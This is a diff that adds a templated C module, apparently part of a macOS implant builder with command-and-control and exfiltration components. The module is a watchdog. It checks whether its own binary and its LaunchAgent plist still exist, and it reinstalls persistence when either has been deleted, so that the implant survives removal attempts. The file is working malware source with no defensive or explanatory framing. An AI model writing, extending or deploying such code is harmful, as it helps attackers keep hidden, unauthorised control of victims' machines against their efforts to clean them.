@@ -1,0 +1,53 @@
+#include "mod_watchdog.h"
+#include "c2_exfil.h"
+{% if "persistence" in (config.capabilities | map(attribute='name') | list) %}
+#include "mod_persistence.h"
+{% endif %}
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <sys/stat.h>
+#include <libproc.h>
+#include <time.h>
+
+int mod_watchdog_init(void)    { return 0; }
+void mod_watchdog_cleanup(void) {}
+
+static time_t _last_beacon = 0;
+
+int mod_watchdog_tick(const char *host, int port) {
+    (void)host; (void)port;
+    time_t now = time(NULL);
+    _last_beacon = now;
+
+    /* Verify our binary still exists at its installed path */
+    char self[512] = {0};
+    proc_pidpath(getpid(), self, sizeof(self));
+
+    if (self[0] && access(self, F_OK) != 0) {
+        /* Binary was deleted — reinstall persistence and exit so
+           the LaunchAgent restarts us from the stable copy */
+{% if "persistence" in (config.capabilities | map(attribute='name') | list) %}
+        mod_persistence_install();
+{% endif %}
+        return -1;
+    }
+
+    /* Check if persistence plist still exists */
+    {
+        const char *home = getenv("HOME");
+        if (home) {
+            char la[512];
+            snprintf(la, sizeof(la),
+                "%s/Library/LaunchAgents/{{ bundle_id }}.plist", home);
+            if (access(la, F_OK) != 0) {
+{% if "persistence" in (config.capabilities | map(attribute='name') | list) %}
+                mod_persistence_install();
+{% endif %}
+            }
+        }
+    }
+    return 0;
+}
